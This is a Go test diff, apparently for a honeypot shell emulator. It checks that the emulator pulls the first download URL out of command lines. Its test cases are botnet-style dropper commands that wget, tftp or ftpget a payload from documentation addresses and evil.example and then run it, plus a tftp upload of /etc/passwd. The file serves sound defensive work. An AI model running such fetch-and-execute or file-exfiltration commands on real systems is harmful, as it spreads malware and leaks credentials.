@@ -257,3 +257,41 @@ func TestRouterNetworkAndKernel(t *testing.T) {
 		t.Errorf("prompt after hostname: %q (ash reads the name once)", p)
 	}
 }
+
+// TakeURL: the first URL wget / tftp -g / ftpget tried in the line, with its variables expanded, by
+// whatever way the command ran. Nothing for what wouldn't fetch (usage errors, https, tftp -p, no host).
+func TestTakeURL(t *testing.T) {
+	tests := []struct{ line, want string }{
+		{"cd /tmp; for a in arm mips x86; do wget http://203.0.113.5/bins/$a -O .x; ./.x; done", "http://203.0.113.5/bins/arm"},
+		{"H=203.0.113.5; wget http://$H/x.sh; sh x.sh", "http://203.0.113.5/x.sh"},
+		{"U=203.0.113.5:8080/y; /bin/busybox wget -qO- $U | sh", "http://203.0.113.5:8080/y"},
+		{"wget ftp://203.0.113.5/f; wget http://203.0.113.6/g", "ftp://203.0.113.5/f"}, // the first one only
+		{"wget http://evil.example/n", "http://evil.example/n"},                        // a name that doesn't resolve
+		{"R=bins.mips; tftp -g -r $R -l x 203.0.113.6 6969", "tftp://203.0.113.6:6969/bins.mips"},
+		{"tftp -g -l /a/b 203.0.113.6", "tftp://203.0.113.6/a/b"},
+		{"P=2121; ftpget -P $P 203.0.113.7 x /pub/bot", "ftp://203.0.113.7:2121/pub/bot"},
+		{"ftpget 203.0.113.7 r", "ftp://203.0.113.7/r"},
+		// every way a command runs
+		{"(wget http://203.0.113.5/s) | cat", "http://203.0.113.5/s"},
+		{"X=$(wget -qO- http://203.0.113.5/q); echo $X", "http://203.0.113.5/q"},
+		{"nohup wget http://203.0.113.5/j &", "http://203.0.113.5/j"},
+		{"sh -c 'wget http://203.0.113.5/c'", "http://203.0.113.5/c"},
+		{"echo 'wget http://203.0.113.5/$1' > /tmp/s; sh /tmp/s arm", "http://203.0.113.5/arm"},
+		{"f() { busybox tftp -g -r $1 203.0.113.6; }; f mpsl", "tftp://203.0.113.6/mpsl"},
+		// nothing fetched
+		{"wget; wget -T x http://203.0.113.5/a; wget https://203.0.113.5/a", ""},
+		{"tftp -g 203.0.113.6; tftp -p -l /etc/passwd 203.0.113.6; tftp -g -r x -b 1 203.0.113.6", ""},
+		{"ftpget 203.0.113.7; ftpget '' r; wget $IP/bins.sh; tftp -g -r x ''", ""},
+		{"echo wget http://203.0.113.5/e; curl http://203.0.113.5/c", ""}, // (the services take these from the text)
+	}
+	for _, tt := range tests {
+		s := NewShell()
+		s.Run(tt.line)
+		if got := s.TakeURL(); got != tt.want {
+			t.Errorf("Run(%q): TakeURL() = %q, want %q", tt.line, got, tt.want)
+		}
+		if again := s.TakeURL(); again != "" {
+			t.Errorf("Run(%q): taken twice: %q", tt.line, again)
+		}
+	}
+}
